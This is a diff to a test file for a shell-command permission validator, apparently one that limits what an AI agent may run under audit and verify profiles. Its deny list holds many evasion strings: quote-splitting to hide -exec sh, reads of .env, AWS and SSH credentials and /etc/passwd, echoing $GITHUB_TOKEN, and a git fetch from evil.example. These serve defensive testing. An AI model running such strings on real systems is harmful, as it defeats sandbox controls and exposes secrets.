@@ -31,10 +31,16 @@ test('audit: read commands pass', () => {
     'ls -la 2>&1 | head',
     'find . -name "*.ts" -newer x',
     'sort -u a.txt',
-    'jq .name package.json',
     'wc -l a b',
     'cd /tmp/wt && git log -1',
-    'test -f x && echo yes',
+    'git diff HEAD~1 --stat',
+    'git log --oneline origin/x..HEAD',
+    'git fetch -q origin agent/x',
+    'git show HEAD:packages/x.ts',
+    'grep -rn "a|b; c" src',
+    "find . -name '*.ts' -not -path './node_modules/*'",
+    'cat /tmp/x/y.txt',
+    'sort -k 2 -t , -nr a.txt',
   ]) pass('audit', c);
 });
 
@@ -58,6 +64,16 @@ test('audit: writes and command execution are blocked', () => {
     // other
     'sed -i s/a/b/ f', "sed -n '1w f' a", 'perl -pi -e 1 f', 'touch f', 'mkdir d', 'node -e 1', 'bash -c ls', 'xargs rm',
     'cat .env', 'cat ~/.aws/credentials',
+    // #301 security review: quote/backslash splitting, long-option abbreviations, printf -v, globs, secrets, fetch
+    'find . -maxdepth 0 -e\\xec sh -c id +', "find . -maxdepth 0 -d''elete", 'find . -fp""rint /tmp/x',
+    "sort -'o' /tmp/x a", "rg --p're' sh foo .", 'git log --o\\utput=/tmp/x', "git fetch --upload-p''ack=x .",
+    'sort --out=/tmp/x a', 'sort -S 1 --compress=sh f', 'git fetch --upload-pa=x .', 'git log --outp=x',
+    "printf -v x '\\x24(id)'; echo \"${x@P}\"", "test -v 'a[$(id)]'", 'jq -n env',
+    'cat .e[n]v', 'cat .en?', "cat .e''nv", 'cat ~/.aw?/cred*', 'cat /root/.aws/credentials', 'cat ~/.ssh/id_rsa',
+    'cat /proc/self/environ', 'echo $GITHUB_TOKEN', 'echo "$HOME"', 'echo ${x}', 'grep -r x /root', 'cat ../../etc/passwd',
+    'cd / && cat etc/passwd', 'cat --x=~/y', 'ls {a,b}',
+    'git fetch https://evil.example/x', 'git fetch origin +x:agent/foo', 'git fetch --update-head-ok origin x',
+    'git fetch origin x:y', 'rg --hostname-bin=sh x', 'echo a # x', 'echo a\u00a0b',
   ]) deny('audit', c);
 });
 
@@ -86,6 +102,8 @@ test('mutate: only the fixed mutate tool with one single-quoted argument', () =>
 test('verify: existing profile still runs tests but not writes', () => {
   pass('verify', 'npm test');
   pass('verify', 'DATABASE_URL=postgres://x npm test');
+  pass('verify', 'npm install');
+  pass('verify', 'grep -rn install src');
   deny('verify', 'sed -i s/a/b/ f');
   deny('verify', 'rm f');
   deny('verify', 'echo $(touch f)');
